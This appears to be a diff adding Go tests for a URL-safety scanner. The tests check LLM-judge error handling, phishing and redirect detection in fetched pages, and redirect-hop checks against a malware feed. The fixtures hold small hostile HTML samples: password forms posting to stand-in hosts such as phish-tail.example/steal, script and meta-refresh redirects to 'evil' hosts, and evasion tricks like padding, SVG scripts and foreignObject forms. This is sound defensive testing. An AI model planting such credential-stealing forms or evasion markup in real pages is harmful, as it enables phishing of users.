@@ -479,6 +479,30 @@ func TestLLMJudge(t *testing.T) {
 				}
 			})
 		}
+
+		// 含 "safety" / "moderation" 字样的普通参数或权限 400/403 错报绝不得误判为内容审核拦截导致自动封禁。
+		for _, nonFilter := range []struct {
+			name   string
+			status int
+			body   string
+		}{
+			{
+				name:   "invalid safety_settings parameter",
+				status: http.StatusBadRequest,
+				body:   `{"error":{"code":"invalid_request_error","message":"Unknown parameter: 'safety_settings'"}}`,
+			},
+			{
+				name:   "missing moderation scope",
+				status: http.StatusForbidden,
+				body:   `{"error":{"code":"insufficient_permissions","message":"API key lacks moderation scope"}}`,
+			},
+		} {
+			t.Run(nonFilter.name, func(t *testing.T) {
+				if isContentFilterHTTPResponse(nonFilter.status, []byte(nonFilter.body)) {
+					t.Fatalf("isContentFilterHTTPResponse(%d, %s) = true, want false", nonFilter.status, nonFilter.body)
+				}
+			})
+		}
 	})
 
 	t.Run("enforces local budget limit via defer without dialing upstream", func(t *testing.T) {
@@ -1579,5 +1603,115 @@ func TestPipelineScriptOnlyFormInputsAndScriptRedirect(t *testing.T) {
 		if !strings.Contains(gotPrompt, want) {
 			t.Errorf("LLM prompt missing %q:\n%s", want, gotPrompt)
 		}
+	}
+}
+
+func TestExtractPageContentAdversarialBypasses(t *testing.T) {
+	base, _ := url.Parse("https://landing.example/page")
+
+	t.Run("padding beyond 4KiB does not hide trailing phishing form or script", func(t *testing.T) {
+		padding := strings.Repeat("safe benign filler words ", 250) // > 6 KiB
+		doc := `<html><body><p>` + padding + `</p>` +
+			`<form action="https://phish-tail.example/steal"><input type="password" placeholder="enter password"></form>` +
+			`<script>location.href="https://evil-tail.example/go";</script></body></html>`
+		page, err := ExtractPageContent("text/html", strings.NewReader(doc), DefaultMaxBodyBytes, DefaultMaxExtractedTextBytes)
+		if err != nil {
+			t.Fatalf("ExtractPageContent: %v", err)
+		}
+		resolvePageTargets(&page, base)
+		if !page.HasForm || !page.HasPasswordInput || !page.HasScript {
+			t.Fatalf("missing trailing signals: form=%v pw=%v script=%v", page.HasForm, page.HasPasswordInput, page.HasScript)
+		}
+		if len(page.FormActions) != 1 || page.FormActions[0] != "https://phish-tail.example/steal" {
+			t.Fatalf("FormActions = %v, want [https://phish-tail.example/steal]", page.FormActions)
+		}
+		if len(page.ScriptTargets) != 1 || page.ScriptTargets[0] != "https://evil-tail.example/go" {
+			t.Fatalf("ScriptTargets = %v, want [https://evil-tail.example/go]", page.ScriptTargets)
+		}
+	})
+
+	t.Run("svg script, foreignObject form, and stray end tags cannot bypass extraction", func(t *testing.T) {
+		doc := `<html><body>` +
+			`</style></script>` +
+			`<svg><script>window.location="https://svg-evil.example/a";</script>` +
+			`<foreignObject><form action="https://fo-phish.example/login"><input type="password" name="pwd"></form></foreignObject></svg>` +
+			`<button formaction="https://btn-phish.example/submit">Go</button>` +
+			`</body></html>`
+		page, err := ExtractPageContent("text/html", strings.NewReader(doc), DefaultMaxBodyBytes, DefaultMaxExtractedTextBytes)
+		if err != nil {
+			t.Fatalf("ExtractPageContent: %v", err)
+		}
+		resolvePageTargets(&page, base)
+		if !page.HasScript || len(page.ScriptTargets) != 1 || page.ScriptTargets[0] != "https://svg-evil.example/a" {
+			t.Fatalf("svg script missed: hasScript=%v targets=%v", page.HasScript, page.ScriptTargets)
+		}
+		if !page.HasForm || !page.HasPasswordInput {
+			t.Fatalf("foreignObject form missed: hasForm=%v hasPassword=%v", page.HasForm, page.HasPasswordInput)
+		}
+		if !strings.Contains(strings.Join(page.FormActions, ","), "https://fo-phish.example/login") ||
+			!strings.Contains(strings.Join(page.FormActions, ","), "https://btn-phish.example/submit") {
+			t.Fatalf("FormActions = %v, want both foreignObject and button formaction", page.FormActions)
+		}
+	})
+
+	t.Run("self-refresh decoy does not hide second space-delimited meta refresh", func(t *testing.T) {
+		doc := `<html><head>` +
+			`<meta http-equiv="refresh" content="0;url=https://landing.example/page">` +
+			`<meta http-equiv="refresh" content="0 url=https://meta-evil.example/trap">` +
+			`</head><body>ok</body></html>`
+		page, err := ExtractPageContent("text/html", strings.NewReader(doc), DefaultMaxBodyBytes, DefaultMaxExtractedTextBytes)
+		if err != nil {
+			t.Fatalf("ExtractPageContent: %v", err)
+		}
+		resolvePageTargets(&page, base)
+		if page.MetaRefresh != "https://meta-evil.example/trap" {
+			t.Fatalf("MetaRefresh = %q, want https://meta-evil.example/trap", page.MetaRefresh)
+		}
+	})
+}
+
+func TestPipelineChecksIntermediateRedirectHopsAgainstL1Feeds(t *testing.T) {
+	var feedBody string
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/feed.txt":
+			_, _ = w.Write([]byte(feedBody))
+		case "/start":
+			http.Redirect(w, r, "/evil-hop", http.StatusFound)
+		case "/evil-hop":
+			http.Redirect(w, r, "/clean-final", http.StatusFound)
+		default:
+			w.Header().Set("Content-Type", "text/html")
+			_, _ = w.Write([]byte(`<html><body>Clean landing page</body></html>`))
+		}
+	}))
+	defer srv.Close()
+	feedBody = srv.URL + "/evil-hop\n"
+
+	u, _ := url.Parse(srv.URL)
+	rules := NewRuleScanner(RuleScannerOptions{
+		HTTPClient: NewSafeHTTPClient(safehttp.ClientOptions{Timeout: time.Second, AllowedHostPorts: []string{u.Host}}),
+	})
+	feeds, err := NewFeedStore(FeedStoreOptions{
+		Sources:    []FeedSource{{Name: "urlhaus", URL: srv.URL + "/feed.txt", Format: FeedFormatURL, Reason: link.BanReasonMalware}},
+		HTTPClient: srv.Client(),
+	})
+	if err != nil {
+		t.Fatalf("NewFeedStore: %v", err)
+	}
+	if _, err := feeds.Refresh(context.Background()); err != nil {
+		t.Fatalf("feeds.Refresh: %v", err)
+	}
+
+	pipeline, err := NewPipeline(PipelineOptions{Rules: rules, Feeds: feeds})
+	if err != nil {
+		t.Fatalf("NewPipeline: %v", err)
+	}
+	v, err := pipeline.Scan(context.Background(), srv.URL+"/start")
+	if err != nil {
+		t.Fatalf("pipeline.Scan: %v", err)
+	}
+	if !v.Unsafe || v.Reason != link.BanReasonMalware {
+		t.Fatalf("intermediate hop verdict = %+v, want unsafe malware from L1 feed", v)
 	}
 }
